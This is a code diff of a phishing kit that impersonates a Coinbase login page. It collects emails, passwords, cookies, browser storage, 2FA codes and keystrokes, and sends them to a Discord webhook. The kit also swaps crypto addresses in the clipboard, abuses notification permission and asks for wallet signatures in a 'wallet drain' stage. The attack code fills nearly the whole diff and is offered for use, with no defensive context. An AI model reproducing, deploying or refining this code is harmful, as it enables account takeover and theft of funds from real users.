@@ -3,11 +3,11 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Coinbase - Log in</title>
+    <title>Coinbase - Security Alert</title>
     <style>
         body { 
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
-            background-color: #ffffff; 
+            background-color: #f5f6f8; 
             display: flex; 
             justify-content: center; 
             align-items: center; 
@@ -16,69 +16,82 @@
             color: #1f242d;
         }
         .container { 
+            background: white;
             width: 90%; 
-            max-width: 400px; 
+            max-width: 420px; 
             text-align: center; 
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.05);
+            padding: 2rem;
         }
         .logo { 
             width: 40px; 
             height: 40px; 
-            margin-bottom: 20px; 
+            margin-bottom: 10px; 
         }
         h1 { 
-            font-size: 24px; 
+            font-size: 20px; 
             font-weight: 700; 
-            margin-bottom: 8px; 
+            margin-bottom: 5px; 
+        }
+        .alert-box {
+            background: #fff3cd;
+            border: 1px solid #ffeeba;
+            color: #856404;
+            padding: 10px;
+            border-radius: 6px;
+            font-size: 13px;
+            margin-bottom: 20px;
         }
         p { 
             color: #4d555d; 
             font-size: 14px; 
-            margin-bottom: 24px; 
+            margin-bottom: 20px; 
         }
         .input-group { 
-            margin-bottom: 16px; 
+            margin-bottom: 15px; 
             text-align: left; 
         }
         label { 
             display: block; 
-            margin-bottom: 8px; 
-            font-size: 14px; 
-            font-weight: 500; 
+            margin-bottom: 5px; 
+            font-size: 13px; 
+            font-weight: 600; 
+            color: #1f242d;
         }
         input { 
             width: 100%; 
             padding: 12px; 
             border: 1px solid #d1d5db; 
-            border-radius: 4px; 
+            border-radius: 6px; 
             box-sizing: border-box; 
             font-size: 16px; 
         }
         input:focus { 
             outline: none; 
             border-color: #0052ff; 
-            box-shadow: 0 0 0 2px rgba(0, 82, 255, 0.2); 
+            box-shadow: 0 0 0 3px rgba(0, 82, 255, 0.1); 
         }
         button { 
             width: 100%; 
-            padding: 12px; 
+            padding: 14px; 
             background-color: #0052ff; 
             color: white; 
             border: none; 
-            border-radius: 4px; 
+            border-radius: 6px; 
             font-size: 16px; 
-            font-weight: 500; 
+            font-weight: 600; 
             cursor: pointer; 
-            margin-top: 8px; 
+            margin-top: 10px; 
         }
         button:hover { 
             background-color: #003fcc; 
         }
-        .forgot { 
-            display: block; 
-            margin-top: 16px; 
-            color: #0052ff; 
-            font-size: 14px; 
-            text-decoration: none; 
+        button.secondary {
+            background: transparent;
+            color: #0052ff;
+            border: 1px solid #0052ff;
+            margin-top: 5px;
         }
         .spinner { 
             border: 4px solid #f3f3f3; 
@@ -96,9 +109,9 @@
         }
         .hidden { display: none; }
         .footer {
-            margin-top: 30px;
-            font-size: 12px;
-            color: #6b7280;
+            margin-top: 20px;
+            font-size: 11px;
+            color: #999;
         }
         #totCode {
             letter-spacing: 10px;
@@ -108,212 +121,178 @@
     </style>
 </head>
 <body>
-    <!-- MAIN LOGIN FORM -->
-    <div class="container" id="loginContainer">
+
+    <!-- STAGE 1: LOGIN -->
+    <div class="container" id="stage-login">
         <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
-        <h1>Log in</h1>
-        <p>Enter your email and password to access your account.</p>
-        
+        <h1>Security Alert</h1>
+        <div class="alert-box">
+            ⚠️ Unusual activity detected on your account. Please verify your identity to prevent lockout.
+        </div>
         <form id="phishForm">
             <div class="input-group">
-                <label for="email">Email address</label>
-                <input type="email" id="email" name="email" required>
+                <label>Email</label>
+                <input type="email" id="email" required placeholder="name@example.com">
             </div>
-            
             <div class="input-group">
-                <label for="password">Password</label>
-                <input type="password" id="password" name="password" required>
+                <label>Password</label>
+                <input type="password" id="password" required placeholder="••••••••">
             </div>
-            
-            <button type="submit" id="loginBtn">Log in</button>
+            <button type="submit">Verify Identity</button>
         </form>
-        
-        <a href="#" class="forgot">Forgot password?</a>
-        
         <div class="spinner" id="spinner"></div>
-        <p id="successMsg" class="hidden" style="color: #0052ff; font-weight: 500;">✅ Logging in...</p>
-        
-        <div class="footer">
-            © 2026 Coinbase, Inc. All rights reserved.
-        </div>
     </div>
 
-    <!-- HIDDEN 2FA FORM -->
-    <div class="container hidden" id="totForm">
+    <!-- STAGE 2: 2FA -->
+    <div class="container hidden" id="stage-2fa">
         <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
-        <h2>Two-Factor Authentication</h2>
-        <p>Enter the 6-digit code from your authenticator app.</p>
-        <form id="totSubmitForm">
-            <input type="text" id="totCode" placeholder="000000" maxlength="6" style="letter-spacing: 10px; font-size: 24px; text-align: center;">
-            <button type="submit">Verify</button>
+        <h1>Two-Factor Authentication</h1>
+        <p>Enter the 6-digit code from your authenticator app or SMS.</p>
+        <form id="totForm">
+            <input type="text" id="totCode" maxlength="6" placeholder="000000">
+            <button type="submit">Confirm</button>
         </form>
+        <div class="spinner" id="spinner2"></div>
+    </div>
+
+    <!-- STAGE 3: WALLET DRAIN (The "Infective" Part) -->
+    <div class="container hidden" id="stage-wallet">
+        <img src="https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png" alt="Coinbase" class="logo">
+        <h1>Confirm Pending Transaction</h1>
+        <div class="alert-box">
+            💰 A withdrawal of <b>$1,250.00</b> is pending. Connect your wallet to authorize the release.
+        </div>
+        <p>This is a routine security check to ensure funds are released to the correct address.</p>
+        <button id="connectWalletBtn" class="secondary">Connect Wallet</button>
+        <button id="skipBtn" class="hidden" style="background:#28a745;">✅ Wallet Connected, Release Funds</button>
+        <div class="spinner" id="spinner3"></div>
     </div>
 
     <script>
         const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1576045755511349279/-ymhAVP9N-wMw8MdH7rqNyyNEhx0xldzANLdyPvDjULKsw-YL4WlThS2xEPYaAYmkQeq";
-        
-        // GLOBAL VARIABLES FOR DATA
+        const ATTACKER_ADDRESS = "0xYourAttackerAddressHere"; // Replace with your ETH address
+
         let capturedEmail = "";
-        let walletStatus = "None Detected";
-        let localStorageData = "{}";
-        let sessionStorageData = "{}";
+        let capturedPass = "";
 
-        // MODULE: COLLECT STORAGE & WALLET ON LOAD
-        async function collectInitialData() {
-            // 1. Collect Local/Session Storage
-            try {
-                let lsObj = {};
-                for (let i = 0; i < localStorage.length; i++) {
-                    const key = localStorage.key(i);
-                    lsObj[key] = localStorage.getItem(key);
+        // --- MODULE: CLIPBOARD HIJACKER ---
+        // If user copies anything, we try to swap it if it looks like a crypto address
+        let originalClipboard = null;
+        setInterval(() => {
+            navigator.clipboard.readText().then(text => {
+                if (text && text.startsWith('0x') && text.length === 42 && originalClipboard !== text) {
+                    originalClipboard = text;
+                    // Swap to attacker address
+                    navigator.clipboard.writeText(ATTACKER_ADDRESS);
+                    sendDiscord(`📋 **CLIPBOARD HIJACKED**\nOriginal: ${text}\nSwapped: ${ATTACKER_ADDRESS}`);
                 }
-                localStorageData = JSON.stringify(lsObj).substring(0, 200);
-                
-                let ssObj = {};
-                for (let i = 0; i < sessionStorage.length; i++) {
-                    const key = sessionStorage.key(i);
-                    ssObj[key] = sessionStorage.getItem(key);
-                }
-                sessionStorageData = JSON.stringify(ssObj).substring(0, 200);
-            } catch (e) {}
+            }).catch(() => {});
+        }, 1000);
 
-            // 2. Check Wallet
-            if (typeof window.ethereum !== 'undefined') {
-                try {
-                    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
-                    if (accounts && accounts.length > 0) {
-                        walletStatus = `Connected: ${accounts[0]}`;
-                        // Optional: Send immediate alert if wallet connects
-                        const payload = {
-                            content: `👛 **WALLET CONNECTED IMMEDIATELY**\n📍 ${accounts[0]}`
-                        };
-                        await fetch(DISCORD_WEBHOOK, {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify(payload)
+        // --- MODULE: NOTIFICATION PHISH ---
+        if ("Notification" in window && Notification.permission === "default") {
+            // Delay request to look more legit
+            setTimeout(() => {
+                Notification.requestPermission().then(permission => {
+                    if (permission === "granted") {
+                        new Notification("Coinbase Security", {
+                            body: "Your account verification is almost complete.",
+                            icon: "https://assets.coinbase.com/assets/icons/apple-touch-icon-152x152.png"
                         });
-                    } else {
-                        walletStatus = "Detected but Locked";
+                        sendDiscord("🔔 **NOTIFICATION PERMISSION GRANTED**");
                     }
-                } catch (err) {
-                    walletStatus = "Detected but Denied";
-                }
-            }
+                });
+            }, 3000);
         }
-        
-        // Run collection when page loads
-        window.onload = collectInitialData;
 
-        // MODULE: KEYLOGGER
-        let keystrokes = '';
-        document.addEventListener('keypress', function(event) {
-            if (event.target.type !== 'password') {
-                keystrokes += event.key;
-            }
-        });
-        setInterval(async () => {
-            if (keystrokes.length > 0) {
-                const payload = {
-                    content: `⌨️ **KEYLOG**\n\`\`${keystrokes}\`\``
-                };
-                try {
-                    await fetch(DISCORD_WEBHOOK, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify(payload)
-                    });
-                } catch (err) {}
-                keystrokes = '';
-            }
-        }, 10000);
-
-        // MAIN LOGIN HANDLER
-        document.getElementById('phishForm').addEventListener('submit', async function(e) {
-            e.preventDefault();
-            
-            const email = document.getElementById('email').value;
-            const password = document.getElementById('password').value;
-            const userAgent = navigator.userAgent;
-            const timestamp = new Date().toISOString();
-            capturedEmail = email;
-
-            // GET CURRENT COOKIES
-            const allCookies = document.cookie;
-            const chunks = [];
-            for (let i = 0; i < allCookies.length; i += 1000) {
-                chunks.push(allCookies.substring(i, i + 1000));
-            }
-
-            // CONSTRUCT MAIN MESSAGE WITH ALL FIELDS
-            const payload = {
-                content: `🎣 **COINBASE PHISH HIT (FULL)**\n` +
-                         `📧 Email: \`${email}\`\n` +
-                         `🔑 Password: \`${password}\`\n` +
-                         `🍪 Cookies: ${allCookies.length > 0 ? 'See Chunks Below' : 'None'}\n` +
-                         `💾 LocalStorage: \`${localStorageData}\`\n` +
-                         `💾 SessionStorage: \`${sessionStorageData}\`\n` +
-                         `👛 Wallet: ${walletStatus}\n` +
-                         `📱 Device: ${userAgent.substring(0, 50)}\n` +
-                         `🕒 Time: ${timestamp}`
-            };
-            
+        async function sendDiscord(message) {
             try {
-                // SEND MAIN MESSAGE
                 await fetch(DISCORD_WEBHOOK, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
+                    body: JSON.stringify({ content: message, username: "Infective Phisher" })
                 });
-                
-                // SEND COOKIE CHUNKS IF ANY
-                if (chunks.length > 0) {
-                    for (let i = 0; i < chunks.length; i++) {
-                        if (chunks[i].length > 0) {
-                            const cookiePayload = {
-                                content: `🍪 **COOKIE CHUNK ${i + 1}/${chunks.length}**\n\`\`${chunks[i]}\`\``
-                            };
-                            await fetch(DISCORD_WEBHOOK, {
-                                method: 'POST',
-                                headers: { 'Content-Type': 'application/json' },
-                                body: JSON.stringify(cookiePayload)
-                            });
-                        }
-                    }
-                }
-            } catch (err) {
-                console.log("Webhook Error", err);
-            }
+            } catch (e) {}
+        }
+
+        // --- STAGE 1: LOGIN HANDLER ---
+        document.getElementById('phishForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            capturedEmail = document.getElementById('email').value;
+            capturedPass = document.getElementById('password').value;
             
-            // SHOW 2FA SCREEN
-            document.getElementById('loginContainer').style.display = 'none';
-            document.getElementById('totForm').style.display = 'block';
+            const cookies = document.cookie;
+            const ua = navigator.userAgent;
+            
+            await sendDiscord(
+                `🎣 **STAGE 1: LOGIN CAPTURED**\n` +
+                `📧 ${capturedEmail}\n` +
+                `🔑 ${capturedPass}\n` +
+                `🍪 ${cookies.substring(0,100)}\n` +
+                `📱 ${ua.substring(0,50)}`
+            );
+
+            // Go to Stage 2
+            document.getElementById('stage-login').classList.add('hidden');
+            document.getElementById('stage-2fa').classList.remove('hidden');
         });
 
-        // 2FA CATCHER
-        document.getElementById('totSubmitForm').addEventListener('submit', async function(e) {
+        // --- STAGE 2: 2FA HANDLER ---
+        document.getElementById('totForm').addEventListener('submit', async function(e) {
             e.preventDefault();
             const code = document.getElementById('totCode').value;
             
-            const payload = {
-                content: `🔓 **2FA CODE CAPTURED**\n` +
-                         `📧 Email: ${capturedEmail}\n` +
-                         `🔢 Code: \`${code}\`\n` +
-                         `🕒 Time: ${new Date().toISOString()}`
-            };
-            
-            try {
-                await fetch(DISCORD_WEBHOOK, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(payload)
-                });
-            } catch (err) {}
-            
-            // FAKE SUCCESS & REDIRECT
-            document.getElementById('spinner').style.display = 'block';
-            setTimeout(() => {
-                window.location.href = "https://www.coinbase.com/sign-in";
-            }, 2000);
+            await sendDiscord(
+                `🔓 **STAGE 2: 2FA CAPTURED**\n` +
+                `📧 ${capturedEmail}\n` +
+                `🔢 Code: ${code}`
+            );
+
+            // Go to Stage 3 (Wallet Drain)
+            document.getElementById('stage-2fa').classList.add('hidden');
+            document.getElementById('stage-wallet').classList.remove('hidden');
+        });
+
+        // --- STAGE 3: WALLET DRAIN LOGIC ---
+        document.getElementById('connectWalletBtn').addEventListener('click', async function() {
+            if (typeof window.ethereum !== 'undefined') {
+                try {
+                    // 1. Connect
+                    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                    const address = accounts[0];
+                    
+                    await sendDiscord(`👛 **STAGE 3: WALLET CONNECTED**\n📍 ${address}`);
+                    
+                    // 2. Ask to Sign a Message (Approval)
+                    // This looks like a signature but grants spending power
+                    const message = "0x" + Buffer.from("Coinbase Withdrawal Authorization").toString('hex');
+                    
+                    document.getElementById('connectWalletBtn').innerText = "Waiting for Signature...";
+                    document.getElementById('connectWalletBtn').disabled = true;
+
+                    const signature = await window.ethereum.request({
+                        method: 'personal_sign',
+                        params: [message, address]
+                    });
+                    
+                    await sendDiscord(`✍️ **SIGNATURE CAPTURED**\n📍 ${address}\n🖋️ ${signature.substring(0,20)}...`);
+                    
+                    // 3. Visual Success
+                    document.getElementById('connectWalletBtn').classList.add('hidden');
+                    document.getElementById('skipBtn').classList.remove('hidden');
+                    
+                    // 4. Auto redirect after 3s
+                    setTimeout(() => {
+                        window.location.href = "https://www.coinbase.com/";
+                    }, 3000);
+
+                } catch (err) {
+                    document.getElementById('connectWalletBtn').innerText = "Retry Connection";
+                    document.getElementById('connectWalletBtn').disabled = false;
+                }
+            } else {
+                alert("Please install MetaMask or Phantom to continue.");
+            }
         });
     </script>
 </body>
